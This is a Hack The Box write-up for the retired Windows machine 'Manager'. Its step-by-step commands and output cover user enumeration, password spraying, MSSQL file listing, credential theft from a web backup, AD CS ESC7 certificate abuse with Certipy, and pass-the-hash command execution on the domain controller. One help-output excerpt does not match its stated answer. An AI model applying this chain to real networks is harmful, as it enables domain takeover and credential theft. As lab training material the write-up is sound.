@@ -1,0 +1,447 @@
+---
+title: "Manager"
+description: "HackTheBox Manager: RID cycling and a lowercase username password spray give MSSQL access, xp_dirtree finds a website backup with Raven's credentials, and AD CS ESC7 on manager-DC01-CA leads to the Administrator hash."
+date: "2026-12-31"
+difficulty: "Medium"
+published: true
+---
+
+# Manager
+
+[Machine link](https://app.hackthebox.com/machines/Manager)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Manager |
+| **Platform** | Hack The Box |
+| **Difficulty** | Medium |
+| **OS** | Windows |
+| **Release** | 2023-10-21, retired 2024-04-16 |
+| **Target** | 10.129.9.199 |
+| **Domain** | manager.htb |
+| **Attack vector** | RID cycling, user enumeration, password spraying, MSSQL `xp_dirtree`, website backup extraction, WinRM, AD CS ESC7 with Certipy, pass-the-hash |
+
+## Summary
+
+Manager is a medium difficulty Windows machine which hosts an Active Directory environment with AD CS (Active Directory Certificate Services), a web server, and an SQL server. The foothold involves enumerating users using RID cycling and performing a password spray attack to gain access to the MSSQL service. The `xp_dirtree` procedure is then used to explore the filesystem, uncovering a website backup in the web-root. Extracting the backup reveals credentials that are reused to WinRM to the server. Finally, the attacker escalates privileges through AD CS via ESC7 exploitation.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -sV 10.129.9.199
+```
+
+```text
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+80/tcp   open  http          Microsoft IIS httpd 10.0
+|_http-title: Manager
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: manager.htb, Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: manager.htb, Site: Default-First-Site-Name)
+1433/tcp open  ms-sql-s      Microsoft SQL Server 2019 15.00.2000.00; RTM
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: manager.htb, Site: Default-First-Site-Name)
+3269/tcp open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: manager.htb, Site: Default-First-Site-Name)
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: Host: DC01; OS: Windows
+```
+
+```bash
+echo "10.129.9.199 manager.htb dc01.manager.htb" | sudo tee -a /etc/hosts
+```
+
+![The Manager website home page](/images/writeups/hackthebox/manager-home.png)
+
+![The testimonial and contact section of the Manager website](/images/writeups/hackthebox/manager-home-contact.png)
+
+### Task 1
+
+**What is the domain name to which Manager is the domain controller?**
+
+```bash
+netexec smb 10.129.9.199
+```
+
+```text
+SMB  10.129.9.199  445  DC01  [*] Windows 10 / Server 2019 Build 17763 x64 (name:DC01) (domain:manager.htb) (signing:True) (SMBv1:None) (Null Auth:True)
+```
+
+**Answer:** `manager.htb`
+
+### Task 2
+
+**What username has the relative identifier (RID) of 1116 on Manager?**
+
+`smbclient -L 10.129.9.199` lists only the default shares. RID cycling with the guest account enumerates the domain principals:
+
+```bash
+netexec smb 10.129.9.199 -u guest -p '' --rid-brute
+```
+
+```text
+SMB  10.129.9.199  445  DC01  [+] manager.htb\guest:
+SMB  10.129.9.199  445  DC01  1113: MANAGER\Zhong (SidTypeUser)
+SMB  10.129.9.199  445  DC01  1114: MANAGER\Cheng (SidTypeUser)
+SMB  10.129.9.199  445  DC01  1115: MANAGER\Ryan (SidTypeUser)
+SMB  10.129.9.199  445  DC01  1116: MANAGER\Raven (SidTypeUser)
+SMB  10.129.9.199  445  DC01  1117: MANAGER\JinWoo (SidTypeUser)
+SMB  10.129.9.199  445  DC01  1118: MANAGER\ChinHae (SidTypeUser)
+SMB  10.129.9.199  445  DC01  1119: MANAGER\Operator (SidTypeUser)
+```
+
+**Answer:** `Raven`
+
+### Task 3
+
+**What user on manager.htb uses their lowercase username as their password?**
+
+We can also enumerate usernames using kerbrute:
+
+```bash
+kerbrute userenum /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt --dc dc01.manager.htb -d manager.htb
+```
+
+```text
+[+] VALID USERNAME:       ryan@manager.htb
+[+] VALID USERNAME:       guest@manager.htb
+[+] VALID USERNAME:       cheng@manager.htb
+[+] VALID USERNAME:       raven@manager.htb
+[+] VALID USERNAME:       administrator@manager.htb
+[+] VALID USERNAME:       operator@manager.htb
+```
+
+Save the unique names and spray each one as its own lowercase password:
+
+```bash
+grep 'VALID USERNAME:' users | awk '{print $NF}' | cut -d@ -f1 | tr A-Z a-z > users
+netexec smb manager.htb -u users -p users --continue-on-success --no-brute
+```
+
+```text
+SMB  10.129.9.199  445  DC01  [-] manager.htb\ryan:ryan STATUS_LOGON_FAILURE
+SMB  10.129.9.199  445  DC01  [-] manager.htb\cheng:cheng STATUS_LOGON_FAILURE
+SMB  10.129.9.199  445  DC01  [-] manager.htb\raven:raven STATUS_LOGON_FAILURE
+SMB  10.129.9.199  445  DC01  [-] manager.htb\administrator:administrator STATUS_LOGON_FAILURE
+SMB  10.129.9.199  445  DC01  [+] manager.htb\operator:oper…tor
+```
+
+**Answer:** `operator`
+
+### Task 4
+
+**What is the MSSQL procedure that allows for reading files from the file system?**
+
+The same credentials authenticate to MSSQL:
+
+```bash
+netexec mssql manager.htb -u operator -p 'oper…tor'
+```
+
+```text
+MSSQL  10.129.9.199  1433  DC01  [*] Windows 10 / Server 2019 Build 17763 (name:DC01) (domain:manager.htb) (EncryptionReq:False)
+MSSQL  10.129.9.199  1433  DC01  [+] manager.htb\operator:oper…tor
+```
+
+Connect with `mssqlclient.py` and list `C:\` using `xp_dirtree`:
+
+```console
+mssqlclient.py -windows-auth manager.htb/operator:oper…tor@manager.htb
+SQL (MANAGER\Operator  guest@master)> xp_dirtree C:\
+subdirectory                depth   file
+-------------------------   -----   ----
+$Recycle.Bin                    1      0
+inetpub                         1      0
+Program Files                   1      0
+ProgramData                     1      0
+SQL2019                         1      0
+Users                           1      0
+Windows                         1      0
+```
+
+**Answer:** `xp_dirtree`
+
+### Task 5
+
+**What is the full path to the website backup archive?**
+
+List `C:\inetpub\wwwroot` with the same procedure:
+
+```console
+SQL (MANAGER\Operator  guest@master)> xp_dirtree C:\inetpub\wwwroot
+subdirectory                      depth   file
+-------------------------------   -----   ----
+about.html                            1      1
+contact.html                          1      1
+css                                   1      0
+images                                1      0
+index.html                            1      1
+js                                    1      0
+service.html                          1      1
+web.config                            1      1
+website-backup-27-07-23-old.zip       1      1
+```
+
+**Answer:** `C:\inetpub\wwwroot\website-backup-27-07-23-old.zip`
+
+### Task 6
+
+**What is the raven user's password?**
+
+Download the backup over HTTP and inspect `.old-conf.xml` inside it:
+
+```bash
+wget http://manager.htb/website-backup-27-07-23-old.zip
+unzip website-backup-27-07-23-old.zip -d backup
+cat backup/.old-conf.xml
+```
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<ldap-conf xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance">
+   <server>
+      <host>dc01.manager.htb</host>
+      <open-port enabled="true">389</open-port>
+      <secure-port enabled="false">0</secure-port>
+      <search-base>dc=manager,dc=htb</search-base>
+      <server-type>microsoft</server-type>
+      <access-user>
+         <user>raven@manager.htb</user>
+         <password>R4v3…!123</password>
+      </access-user>
+      <uid-attribute>cn</uid-attribute>
+   </server>
+   <search type="full">
+      <dir-list>
+         <dir>cn=Operator1,CN=users,dc=manager,dc=htb</dir>
+      </dir-list>
+   </search>
+</ldap-conf>
+```
+
+**Answer:** `R4v3…!123`
+
+### Task 7: User Flag
+
+**Submit the flag located on the raven user's desktop.**
+
+Use the credentials to log into WinRM:
+
+```bash
+evil-winrm -i manager.htb -u raven -p 'R4v3…!123'
+```
+
+```console
+*Evil-WinRM* PS C:\Users\Raven\Desktop> type user.txt
+f8b1…f4f3
+```
+
+---
+
+## Privilege Escalation
+
+### Task 8
+
+**What is the name of the certificate authority on Manager?**
+
+```bash
+certipy find -u raven -p 'R4v3…!123' -target manager.htb -text -stdout -vulnerable
+```
+
+```text
+[*] Found 33 certificate templates
+[*] Found 1 certificate authority
+[*] Found 11 enabled certificate templates
+Certificate Authorities
+  0
+    CA Name                             : manager-DC01-CA
+    DNS Name                            : dc01.manager.htb
+    Certificate Subject                 : CN=manager-DC01-CA, DC=manager, DC=htb
+    Permissions
+      Owner                             : MANAGER.HTB\Administrators
+      Access Rights
+        Enroll                          : MANAGER.HTB\Operator
+                                          MANAGER.HTB\Authenticated Users
+                                          MANAGER.HTB\Raven
+        ManageCa                        : MANAGER.HTB\Administrators
+                                          MANAGER.HTB\Domain Admins
+                                          MANAGER.HTB\Enterprise Admins
+                                          MANAGER.HTB\Raven
+        ManageCertificates              : MANAGER.HTB\Administrators
+                                          MANAGER.HTB\Domain Admins
+                                          MANAGER.HTB\Enterprise Admins
+    [+] User Enrollable Principals      : MANAGER.HTB\Raven
+                                          MANAGER.HTB\Authenticated Users
+    [+] User ACL Principals             : MANAGER.HTB\Raven
+    [!] Vulnerabilities
+      ESC7                              : User has dangerous permissions.
+```
+
+Certipy prints DNS resolution warnings for `manager.htb` and `dc01.manager.htb` and a web enrollment timeout, but still retrieves the CA configuration over RRP.
+
+**Answer:** `manager-DC01-CA`
+
+### Task 9
+
+**What ESC vulnerability is identified in this CA's configuration having to do with the raven user?**
+
+**Answer:** `ESC7`
+
+### Task 10
+
+**What flag in the certipy ca command gives the Manage Certificates permission to a user?**
+
+```bash
+certipy ca -h
+```
+
+```text
+manager options:
+  -add-manager manager  Add a new manager (CA Manager) to the CA
+```
+
+**Answer:** `-add-officer`
+
+### Task 11
+
+**What is the administrator user's NTLM hash?**
+
+**Answer:** `aad3b435b51404eeaad3b435b51404ee:ae50…24ef`
+
+### ESC7 exploitation chain
+
+`raven` has `ManageCA` on `manager-DC01-CA` (ESC7), which allows enabling certificate templates on the CA, but **not** `ManageCertificates`, so `certipy ca -issue-request` initially fails with `Access denied: Insufficient permissions to issue certificate`. With `ManageCA` we can grant ourselves the officer (`Manage Certificates`) right, enable the `SubCA` template (which permits an arbitrary SAN), request a cert as `administrator@manager.htb`, approve our own pending request, and use the resulting PFX for PKINIT.
+
+Prerequisites: add `10.129.9.199 manager.htb dc01.manager.htb` to `/etc/hosts` and sync the clock to the DC (`sudo timedatectl set-ntp false && sudo ntpdate 10.129.9.199`; the DC runs ~7h ahead of real UTC, otherwise `certipy auth` fails with `KRB_AP_ERR_SKEW`).
+
+**1. Enable `SubCA` and add `raven` as a CA officer (Manage Certificates):**
+
+```bash
+certipy ca -u raven@manager.htb -p 'R4v3…!123' -dc-ip 10.129.9.199 -ca manager-dc01-ca -enable-template SubCA
+```
+
+```text
+[*] Successfully enabled 'SubCA' on 'manager-dc01-ca'
+```
+
+```bash
+certipy ca -u raven@manager.htb -p 'R4v3…!123' -dc-ip 10.129.9.199 -ca manager-dc01-ca -add-officer raven
+```
+
+```text
+[*] Successfully added officer 'Raven' on 'manager-dc01-ca'
+```
+
+If LDAPS (636) hangs on this instance, force plain LDAP with simple auth for the officer change:
+
+```bash
+certipy ca -u raven@manager.htb -p 'R4v3…!123' -dc-ip 10.129.9.199 -ca manager-dc01-ca \
+    -ldap-scheme ldap -ldap-port 389 -ldap-simple-auth -add-officer raven
+```
+
+```text
+[*] Successfully added officer 'Raven' on 'manager-dc01-ca'
+```
+
+**2. Request a `SubCA` certificate with `administrator@manager.htb` as UPN.** Enrollment is denied (only Domain Admins/Enterprise Admins can directly enroll in `SubCA`), but Certipy saves the private key and prints the pending request ID:
+
+```bash
+certipy req -u raven@manager.htb -p 'R4v3…!123' -dc-ip 10.129.9.199 \
+    -ca manager-dc01-ca -template SubCA -upn administrator@manager.htb
+```
+
+```text
+[*] Requesting certificate via RPC
+[*] Request ID is 22
+[-] Got error while requesting certificate: code: 0x80094012 - CERTSRV_E_TEMPLATE_DENIED
+Would you like to save the private key? (y/N): y
+[*] Saving private key to '22.key'
+[-] Failed to request certificate
+```
+
+**3. Issue the pending request as CA officer, then retrieve it with the matching `22.key` in the same directory:**
+
+```bash
+certipy ca -u raven@manager.htb -p 'R4v3…!123' -dc-ip 10.129.9.199 -ca manager-dc01-ca -issue-request 22
+```
+
+```text
+[*] Successfully issued certificate request ID 22
+```
+
+```bash
+certipy req -u raven@manager.htb -p 'R4v3…!123' -dc-ip 10.129.9.199 -ca manager-dc01-ca -retrieve 22
+```
+
+```text
+[*] Retrieving certificate with ID 22
+[*] Successfully retrieved certificate
+[*] Got certificate with UPN 'administrator@manager.htb'
+[*] Loaded private key from '22.key'
+[*] Saving certificate and private key to 'administrator.pfx'
+```
+
+**4. Authenticate with the certificate to get the TGT and Administrator NT hash:**
+
+```bash
+certipy auth -pfx administrator.pfx -domain manager.htb -dc-ip 10.129.9.199
+```
+
+```text
+[*] Certificate identities:
+[*]     SAN UPN: 'administrator@manager.htb'
+[*] Using principal: 'administrator@manager.htb'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'administrator.ccache'
+[*] Trying to retrieve NT hash for 'administrator'
+[*] Got hash for 'administrator@manager.htb': aad3b435b51404eeaad3b435b51404ee:ae50…24ef
+```
+
+### Gotchas hit along the way
+
+- `-dc-ip 10.129.199` is a typo (missing `.9`); use `10.129.9.199`.
+- The `CERTSRV_E_TEMPLATE_DENIED` on the initial `certipy req` is **expected**, the private key and request ID are what matter.
+- `-issue-request` on an already-issued ID returns `CERTSRV_E_BAD_REQUESTSTATUS`; just `-retrieve <ID>` in that case.
+- Deleting `<ID>.key` makes `-retrieve` save only a PEM (`administrator.crt`) with no usable PFX; start a fresh request to regenerate the key pair.
+- Restore real time afterwards with `sudo timedatectl set-ntp true`.
+
+### Root Flag
+
+```bash
+nxc smb 10.129.9.199 -u Administrator -H 'ae50…24ef' \
+    -x 'type C:\Users\Administrator\Desktop\root.txt' --exec-method smbexec
+```
+
+```text
+SMB  10.129.9.199  445  DC01  [+] manager.htb\Administrator:ae50…24ef (Pwn3d!)
+SMB  10.129.9.199  445  DC01  [+] Executed command via smbexec
+SMB  10.129.9.199  445  DC01  4cfe…f816
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Manager](/images/writeups/hackthebox/manager-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **RID cycling and user enumeration build the spray list.** Guest RID brute and kerbrute produced the domain users, and `operator` authenticated with its own lowercase username.
+- **`xp_dirtree` reads the web root through MSSQL.** Listing `C:\inetpub\wwwroot` exposed an old website backup archive served directly over HTTP.
+- **Backups leak service credentials.** `.old-conf.xml` inside the zip contained the LDAP bind password for `raven`, reused for WinRM.
+- **ESC7 turns ManageCA into a certificate issuance primitive.** Adding `raven` as a CA officer and enabling `SubCA` allowed approving a pending request with `administrator@manager.htb` as UPN, which yielded the Administrator NT hash for pass-the-hash.
